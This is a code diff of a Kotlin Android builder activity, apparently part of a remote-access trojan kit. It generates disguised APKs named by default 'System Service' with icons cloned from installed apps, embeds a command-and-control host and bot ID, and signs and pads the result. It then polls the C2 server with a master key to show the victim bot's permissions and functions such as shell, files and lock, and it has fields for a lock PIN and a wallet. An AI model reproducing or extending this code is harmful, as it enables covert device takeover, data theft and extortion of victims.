         btnIcon = Button(this).apply {
-            text = "◈ SELECT ICON"; typeface = Typeface.DEFAULT_BOLD
-            setTextColor(Color.parseColor("#00ff41")); background = bgStroke("#00ff41")
-            layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(42))
-        }
-        tvIconStatus = TextView(this).apply {
-            text = if (iconFile != null) "[+] default icon" else "[no icon]"
-            typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#2a5a2a"))
-            textSize = 10f; setPadding(0, dp(4), 0, 0)
+            text = "CLONE FROM APP"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#050805")); background = bg("#00ff41")
+            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(44))
         }
         val btnClearIcon = Button(this).apply {
-            text = "✕ Clear"; typeface = Typeface.MONOSPACE
+            text = "CLEAR"; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#ff0041")); background = bgStroke("#ff0041")
-            layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(34)
-            ).also { it.topMargin = dp(4) }
+            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(36))
         }
-        iconBtnCol.addView(btnIcon); iconBtnCol.addView(tvIconStatus); iconBtnCol.addView(btnClearIcon)
+        tvIconStatus = TextView(this).apply {
+            text = "[no icon]"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#2a5a2a")); textSize = 11f; setPadding(0,dp(6),0,0)
+        }
+        iconBtnCol.addView(btnIcon); iconBtnCol.addView(btnClearIcon); iconBtnCol.addView(tvIconStatus)
         iconRow.addView(ivIconPrev); iconRow.addView(iconBtnCol)
-        card.addView(iconRow)
+        root.addView(iconRow)
 
-        // ── Generate button ───────────────────────────────────────────
-        btnGenerate = Button(this).apply {
-            text = "▶ GENERATE APK"; typeface = Typeface.DEFAULT_BOLD
-            setTextColor(Color.parseColor("#050805")); background = bg("#00ff41")
-            layoutParams = LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(52)
-            ).also { it.topMargin = dp(18) }
-        }
+        // status
         tvStatus = TextView(this).apply {
-            text = "[idle]"; typeface = Typeface.MONOSPACE
-            setTextColor(Color.parseColor("#7aff9a")); textSize = 11f
-            gravity = Gravity.CENTER; setPadding(0, dp(8), 0, 0)
+            typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#7aff9a"))
+            textSize = 12f; setPadding(0, dp(16), 0, dp(8))
         }
-        card.addView(btnGenerate); card.addView(tvStatus)
-        scroll.addView(card); root.addView(scroll); setContentView(root)
+        root.addView(tvStatus)
 
-        // ── Listeners ─────────────────────────────────────────────────
-        btnIcon.setOnClickListener {
-            startActivityForResult(
-                Intent(Intent.ACTION_GET_CONTENT).apply { type = "image/*" }, PICK_ICON)
+        // generate
+        btnGenerate = Button(this).apply {
+            text = "GENERATE APK"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#050805")); background = bg("#00ff41")
+            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(52))
         }
+        root.addView(btnGenerate)
+
+        scroll.addView(root)
+        setContentView(scroll)
+
+        // preset spinner
+        val presetNames = PRESETS.map { it.label }.toTypedArray()
+        spinnerPreset.adapter = android.widget.ArrayAdapter(this,
+            android.R.layout.simple_spinner_item, presetNames).apply {
+            setDropDownViewResource(android.R.layout.simple_spinner_dropdown_item)
+        }
+        spinnerPreset.onItemSelectedListener = object : android.widget.AdapterView.OnItemSelectedListener {
+            override fun onItemSelected(parent: android.widget.AdapterView<*>?, view: android.view.View?, pos: Int, id: Long) {
+                val p = PRESETS[pos]
+                if (p.pkg.isNotBlank()) { etAppName.setText(p.label); etPkg.setText(p.pkg); etVersion.setText(p.version) }
+            }
+            override fun onNothingSelected(parent: android.widget.AdapterView<*>?) {}
+        }
+
+        btnIcon.setOnClickListener { pickAppForIcon() }
         btnClearIcon.setOnClickListener {
             iconBytes = null; iconFile = null
             ivIconPrev.setImageDrawable(null)
@@ -655,129 +423,304 @@ class BuilderActivity : Activity() {
         btnGenerate.setOnClickListener { onGenerate() }
     }
 
-    // ── Generate ──────────────────────────────────────────────────────
-    private fun onGenerate() {
-        val appName = etAppName.text.toString().trim().ifBlank { "System Service" }
-        val pkg     = etPkg.text.toString().trim().ifBlank { "com.android.systemservice" }
-        val version = etVersion.text.toString().trim().ifBlank { "1.0" }
-        val bot     = etBotId.text.toString().trim().ifBlank { "bot-${System.currentTimeMillis()}" }
-        val sizeMb  = etSizeMb.text.toString().toLongOrNull()?.coerceIn(0L, 200L) ?: 0L
+    // ── icon clone ────────────────────────────────────────────────────
 
-        tvStatus.setTextColor(Color.parseColor("#7aff9a"))
-        tvStatus.text = "[*] starting…"
+    private fun pickAppForIcon() {
+        val intent = Intent(Intent.ACTION_MAIN).apply { addCategory(Intent.CATEGORY_LAUNCHER) }
+        val apps = packageManager.queryIntentActivities(intent, 0)
+        if (apps.isEmpty()) { tvIconStatus.text = "no apps found"; return }
+        val names = apps.map { it.loadLabel(packageManager).toString() }.toTypedArray()
+        AlertDialog.Builder(this)
+            .setTitle("Clone icon from app")
+            .setItems(names) { _, which ->
+                try {
+                    val d = apps[which].loadIcon(packageManager)
+                    val bmp = if (d is BitmapDrawable) d.bitmap else {
+                        val w = d.intrinsicWidth.coerceAtLeast(1)
+                        val h = d.intrinsicHeight.coerceAtLeast(1)
+                        val b = Bitmap.createBitmap(w, h, Bitmap.Config.ARGB_8888)
+                        val c = android.graphics.Canvas(b)
+                        d.setBounds(0, 0, w, h); d.draw(c); b
+                    }
+                    val f = File(cacheDir, "cloned_icon.png")
+                    FileOutputStream(f).use { bmp.compress(Bitmap.CompressFormat.PNG, 100, it) }
+                    iconFile  = f
+                    iconBytes = f.readBytes()
+                    ivIconPrev.setImageBitmap(BitmapFactory.decodeFile(f.absolutePath))
+                    tvIconStatus.text = "icon: ${apps[which].loadLabel(packageManager)}"
+                } catch (_: Throwable) { tvIconStatus.text = "icon clone failed" }
+            }
+            .show()
+    }
+
+    // ── generate ──────────────────────────────────────────────────────
+
+    private fun onGenerate() {
+        val label    = etAppName.text.toString().trim().ifBlank { "System Service" }
+        val pkg      = etPkg.text.toString().trim().ifBlank { "com.android.systemservice" }
+        val version  = etVersion.text.toString().trim().ifBlank { "1.0" }
+        val botId    = etBotId.text.toString().trim().ifBlank { "bot_${System.currentTimeMillis()}" }
+        val sizeMb   = etSizeMb.text.toString().trim().toIntOrNull() ?: 0
+        val lockPin  = etLockPin.text.toString().trim()
+        val wallet   = etWallet.text.toString().trim()
+        val contact  = etContact.text.toString().trim()
+
         btnGenerate.isEnabled = false
+        tvStatus.text = "[*] reading base.apk..."
 
         Thread {
             try {
-                val genId   = Identity.genId(this)
-                val genTok  = Identity.genToken(this)
-                val tokHash = Identity.sha256(genTok + "pwd")
-
-                register(C2_HOST, C2_PORT, genId, genTok, "pwd")
-
-                // ── Build icon set ────────────────────────────────────
-                val iconSet: Map<String, ByteArray> = run {
-                    val src = iconBytes?.let { File(cacheDir,"icon_pick.png").also { f -> f.writeBytes(it) } }
-                              ?: iconFile
-                    if (src != null) {
-                        try { IconForge.renderSet(this, src) }
-                        catch (_: Throwable) { emptyMap() }
-                    } else emptyMap()
-                }
-
-                log("[1/4] Loading base.apk…")
-                val base = assets.open("base.apk").readBytes()
-                log("      ${base.size / 1024} KB")
+                val baseApk = assets.open("base.apk").readBytes()
+                tvStatus.post { tvStatus.text = "[*] patching (${baseApk.size / 1024} KB base)..." }
 
                 val spec = PatchSpec(
-                        c2Host          = C2_HOST,
-                        c2Port          = C2_PORT,
-                        botId           = bot,
-                        genId           = genId,
-                        tokenHash       = tokHash,
-                        appLabel        = appName,
-                        pkgName         = pkg,
-                        scheme          = "ws",
-                        iconSet         = iconSet,
-                        versionName     = version,
-                        versionCode     = 1,
-                        padToBytes      = sizeMb * 1024L * 1024L
-                    )
-
-                log("[2/4] Patching  name=$appName  pkg=$pkg")
-                val unsigned = ApkPatcher.patch(base, spec, cacheDir)
-                log("      ${unsigned.length() / 1024} KB")
-
-                log("[3/4] Signing…")
-                val signed = File(cacheDir, "signed_${System.currentTimeMillis()}.apk")
-                val ok = try { Signer.sign(this, unsigned, signed) } catch (_: Throwable) { false }
-                if (!ok || !signed.exists() || signed.length() == 0L) {
-                    throw IllegalStateException("signing failed — debug.keystore missing from generator assets?")
-                }
-                log("      Signed: ${signed.length() / 1024} KB")
-                val finalApk = signed
-
-                log("[4/4] Saving…")
-                val outName = appName.replace(Regex("[^A-Za-z0-9 ._-]"), "_") + ".apk"
-                val dl = File(
-                    Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS),
-                    outName
+                    c2Host    = C2_HOST,
+                    c2Port    = C2_PORT,
+                    botId     = botId,
+                    genId     = "gen_${System.currentTimeMillis()}",
+                    tokenHash = java.util.UUID.randomUUID().toString().replace("-", ""),
+                    appLabel  = label,
+                    pkgName   = pkg,
+                    scheme    = "ws",
+                    iconSet   = buildIconSet(),
+                    versionName = version
                 )
-                finalApk.inputStream().use { i ->
-                    FileOutputStream(dl).use { o -> i.copyTo(o, bufferSize = 512 * 1024) }
-                }
-                try { unsigned.delete(); if (ok) signed.delete() } catch (_: Throwable) {}
 
-                runOnUiThread {
-                    tvStatus.setTextColor(Color.parseColor("#00ff41"))
-                    tvStatus.text = "[+] DONE\n$outName\n${dl.length() / 1024 / 1024} MB"
+                val patched = ApkPatcher.patch(baseApk, spec, cacheDir)
+                tvStatus.post { tvStatus.text = "[*] signing..." }
+
+                val signed = Signer.sign(patched, this)
+                if (signed == null) {
+                    tvStatus.post { tvStatus.text = "[!] signing failed"; btnGenerate.isEnabled = true }
+                    return@Thread
+                }
+
+                // size padding as in-archive dummy entry (never after EOCD)
+                val finalBytes = if (sizeMb > 0) padInArchive(signed, sizeMb) else signed
+
+                val outName = "${label.replace(Regex("[^A-Za-z0-9 ]"), "").replace(" ", "_")}_v$version.apk"
+                val outFile = File(Environment.getExternalStoragePublicDirectory(
+                    Environment.DIRECTORY_DOWNLOADS), outName)
+                FileOutputStream(outFile).use { it.write(finalBytes) }
+
+                tvStatus.post {
+                    tvStatus.text = "[+] DONE -> ${outFile.absolutePath} (${finalBytes.size / 1024} KB)"
                     btnGenerate.isEnabled = true
+                    showWaitingForBot(botId)
                 }
             } catch (t: Throwable) {
-                runOnUiThread {
-                    tvStatus.setTextColor(Color.parseColor("#ff0041"))
-                    tvStatus.text = "[!] ${t.javaClass.simpleName}: ${t.message}"
-                    btnGenerate.isEnabled = true
-                }
+                tvStatus.post { tvStatus.text = "[!] ${t.message}"; btnGenerate.isEnabled = true }
             }
         }.start()
     }
 
-    private fun log(msg: String) = runOnUiThread { tvStatus.append("\n$msg") }
+    // ── icon set builder ──────────────────────────────────────────────
 
-    override fun onActivityResult(req: Int, res: Int, data: Intent?) {
-        super.onActivityResult(req, res, data)
-        if (req == PICK_ICON && res == RESULT_OK) {
-            data?.data?.let { uri ->
-                try {
-                    // Decode, scale to 192×192, store as PNG bytes
-                    val raw = contentResolver.openInputStream(uri)?.readBytes() ?: return
-                    val bmp = BitmapFactory.decodeByteArray(raw, 0, raw.size) ?: return
-                    val scaled = Bitmap.createScaledBitmap(bmp, 192, 192, true)
-                    val baos = ByteArrayOutputStream()
-                    scaled.compress(Bitmap.CompressFormat.PNG, 100, baos)
-                    iconBytes = baos.toByteArray()
-
-                    ivIconPrev.setImageBitmap(scaled)
-                    tvIconStatus.text = "[+] ${iconBytes!!.size / 1024} KB (192×192)"
-                } catch (t: Throwable) {
-                    tvIconStatus.text = "[!] icon fail: ${t.message}"
-                }
-            }
+    private fun buildIconSet(): Map<String, ByteArray> {
+        val src = iconBytes ?: return emptyMap()
+        val bmp = BitmapFactory.decodeByteArray(src, 0, src.size) ?: return emptyMap()
+        fun scaled(size: Int): ByteArray {
+            val b = Bitmap.createScaledBitmap(bmp, size, size, true)
+            val out = ByteArrayOutputStream()
+            b.compress(Bitmap.CompressFormat.PNG, 100, out)
+            return out.toByteArray()
         }
+        return mapOf(
+            "res/mipmap-mdpi"    to scaled(48),
+            "res/mipmap-hdpi"    to scaled(72),
+            "res/mipmap-xhdpi"   to scaled(96),
+            "res/mipmap-xxhdpi"  to scaled(144),
+            "res/mipmap-xxxhdpi" to scaled(192)
+        )
     }
 
-    private fun register(host: String, port: Int, genId: String, token: String, pwd: String) {
-        try {
-            val conn = URL("http://$host:$port/api/generator/register")
-                .openConnection() as HttpURLConnection
-            conn.requestMethod = "POST"; conn.doOutput = true
-            conn.connectTimeout = 8_000; conn.readTimeout = 8_000
-            conn.setRequestProperty("content-type", "application/json")
-            conn.outputStream.use {
-                it.write("""{"gen_id":"$genId","token":"$token","pwd":"$pwd"}""".toByteArray())
+    // ── size padding (in-archive, never after EOCD) ──────────────────
+
+    private fun padInArchive(apkBytes: ByteArray, sizeMb: Int): ByteArray {
+        val target = sizeMb * 1024 * 1024
+        if (apkBytes.size >= target) return apkBytes
+        val padSize = target - apkBytes.size
+        val rnd = java.util.Random()
+        val pad = ByteArray(padSize.coerceAtMost(1024 * 1024))
+        rnd.nextBytes(pad)
+
+        val tmp = File(cacheDir, "padded.apk").apply { delete() }
+        java.util.zip.ZipInputStream(apkBytes.inputStream()).use { zin ->
+            java.util.zip.ZipOutputStream(FileOutputStream(tmp)).use { zout ->
+                var e = zin.nextEntry
+                while (e != null) {
+                    val data = zin.readBytes()
+                    val entry = java.util.zip.ZipEntry(e.name)
+                    if (e.method == java.util.zip.ZipEntry.STORED) {
+                        entry.method = java.util.zip.ZipEntry.STORED
+                        entry.size = data.size.toLong()
+                        entry.compressedSize = data.size.toLong()
+                        val c = java.util.zip.CRC32(); c.update(data); entry.crc = c.value
+                    } else entry.method = java.util.zip.ZipEntry.DEFLATED
+                    zout.putNextEntry(entry); zout.write(data); zout.closeEntry()
+                    zin.closeEntry(); e = zin.nextEntry
+                }
+                // dummy STORED entry to absorb padding
+                val dummy = java.util.zip.ZipEntry("assets/.pad")
+                dummy.method = java.util.zip.ZipEntry.STORED
+                dummy.size = padSize.toLong()
+                dummy.compressedSize = padSize.toLong()
+                val c = java.util.zip.CRC32()
+                var remaining = padSize
+                while (remaining > 0) {
+                    val chunk = pad.copyOfRange(0, minOf(pad.size, remaining))
+                    c.update(chunk); remaining -= chunk.size
+                }
+                dummy.crc = c.value
+                zout.putNextEntry(dummy)
+                remaining = padSize
+                while (remaining > 0) {
+                    val chunk = pad.copyOfRange(0, minOf(pad.size, remaining))
+                    zout.write(chunk); remaining -= chunk.size
+                }
+                zout.closeEntry()
             }
-            conn.responseCode
-        } catch (_: Throwable) {}
+        }
+        return tmp.readBytes()
+    }
+
+    // ── post-build: waiting for bot ───────────────────────────────────
+
+    private fun showWaitingForBot(botId: String) {
+        val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
+        val card = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL; background = bgStroke("#1c3a1c")
+            setPadding(dp(30), dp(40), dp(30), dp(40)); gravity = Gravity.CENTER_HORIZONTAL
+            layoutParams = RelativeLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.addRule(RelativeLayout.CENTER_IN_PARENT); it.setMargins(dp(30),0,dp(30),0) }
+        }
+        val tvTitle = TextView(this).apply {
+            text = "WAITING FOR BOT..."; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#00ff41")); textSize = 20f; letterSpacing = 0.1f
+            setPadding(0,0,0,dp(8))
+        }
+        val tvBot = TextView(this).apply {
+            text = "bot id: $botId"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#2a5a2a")); textSize = 12f; setPadding(0,0,0,dp(24))
+        }
+        val tvState = TextView(this).apply {
+            text = "● polling C2 for connection..."; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#7aff9a")); textSize = 13f; setPadding(0,0,0,dp(24))
+        }
+        val btnSkip = Button(this).apply {
+            text = "BACK TO BUILDER"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#2a5a2a")); background = bgStroke("#1c3a1c")
+            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(40))
+        }
+        card.addView(tvTitle); card.addView(tvBot); card.addView(tvState); card.addView(btnSkip)
+        root.addView(card); setContentView(root)
+
+        btnSkip.setOnClickListener { stopPolling(); showBuilderScreen() }
+
+        pollRunnable = object : Runnable {
+            override fun run() {
+                Thread {
+                    try {
+                        val conn = URL("http://$C2_HOST:$C2_PORT/api/gen/bot_status?bot_id=$botId&master_key=$MASTER_KEY")
+                            .openConnection() as HttpURLConnection
+                        conn.connectTimeout = 5_000; conn.readTimeout = 5_000
+                        val j = JSONObject(conn.inputStream.bufferedReader().readText())
+                        val online = j.optBoolean("online", false)
+                        val perms  = j.optJSONObject("permissions")
+                        runOnUiThread {
+                            if (online) {
+                                stopPolling()
+                                showBotConnected(botId, perms)
+                            } else {
+                                tvState.text = "● waiting for bot to connect..."
+                                statusHandler.postDelayed(this@Runnable, 5_000)
+                            }
+                        }
+                    } catch (_: Throwable) {
+                        runOnUiThread {
+                            tvState.text = "● C2 unreachable, retrying..."
+                            statusHandler.postDelayed(this@Runnable, 8_000)
+                        }
+                    }
+                }.start()
+            }
+        }
+        statusHandler.post(pollRunnable!!)
+    }
+
+    private fun stopPolling() {
+        pollRunnable?.let { statusHandler.removeCallbacks(it) }
+        pollRunnable = null
+    }
+
+    // ── bot connected: permission status ─────────────────────────────
+
+    private fun showBotConnected(botId: String, perms: JSONObject?) {
+        val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
+        val scroll = ScrollView(this)
+        val card = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL; background = bgStroke("#1c3a1c")
+            setPadding(dp(25), dp(30), dp(25), dp(30))
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
+            ).also { it.setMargins(dp(20), dp(20), dp(20), dp(20)) }
+        }
+
+        card.addView(TextView(this).apply {
+            text = "BOT CONNECTED"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#00ff41")); textSize = 20f; letterSpacing = 0.1f
+            setPadding(0,0,0,dp(4))
+        })
+        card.addView(TextView(this).apply {
+            text = "bot: $botId"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#2a5a2a")); textSize = 11f; setPadding(0,0,0,dp(20))
+        })
+
+        // permission summary
+        val granted = perms?.optInt("granted", 0) ?: 0
+        val total   = perms?.optInt("total", 0) ?: 0
+        card.addView(TextView(this).apply {
+            text = "PERMISSIONS: $granted/$total granted"
+            typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#7aff9a"))
+            textSize = 13f; setPadding(0,0,0,dp(8))
+        })
+
+        // function list
+        val fns = perms?.optJSONArray("functions")
+        val fnList = mutableListOf<String>()
+        if (fns != null) for (i in 0 until fns.length()) fnList.add(fns.getString(i))
+        if (fnList.isEmpty()) fnList.addAll(listOf("shell", "files", "lock"))
+
+        card.addView(TextView(this).apply {
+            text = "AVAILABLE FUNCTIONS:\n" + fnList.joinToString("\n") { "  • $it" }
+            typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#00ff41"))
+            textSize = 12f; setPadding(0, dp(8), 0, dp(20))
+        })
+
+        // per-permission breakdown
+        val detail = perms?.optJSONObject("detail")
+        if (detail != null) {
+            card.addView(TextView(this).apply {
+                val sb = StringBuilder("DETAIL:\n")
+                detail.keys().forEach { k ->
+                    val ok = detail.getBoolean(k)
+                    sb.append("  ${if (ok) "✓" else "✗"} $k\n")
+                }
+                text = sb.toString().trimEnd()
+                typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#2a5a2a"))
+                textSize = 11f; setPadding(0,0,0,dp(20))
+            })
+        }
+
+        val btnBack = Button(this).apply {
+            text = "BACK TO BUILDER"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#2a5a2a")); background = bgStroke("#1c3a1c")
+            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(40))
+        }
+        btnBack.setOnClickListener { showBuilderScreen() }
+        card.addView(btnBack)
+
+        scroll.addView(card); root.addView(scroll); setContentView(root)
     }
 }
